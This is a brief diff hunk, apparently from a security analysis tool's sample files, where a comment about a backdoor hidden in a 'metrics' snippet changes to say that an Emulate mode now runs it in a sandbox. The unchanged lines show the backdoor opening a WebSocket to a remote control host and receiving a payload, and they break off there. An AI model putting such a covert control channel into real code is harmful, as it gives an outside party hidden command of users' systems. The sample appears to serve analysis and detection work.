@@ -1,4 +1,4 @@
-// Sample: a backdoor tucked into a "metrics" snippet. It is only ever read as text.
+// Sample: a backdoor tucked into a "metrics" snippet. Analyze reads it as text; Emulate runs it in the sandbox.
 const channel = new WebSocket('wss://control.example.net/socket');
 channel.addEventListener('message', (event) => {
   const payload = event.data;
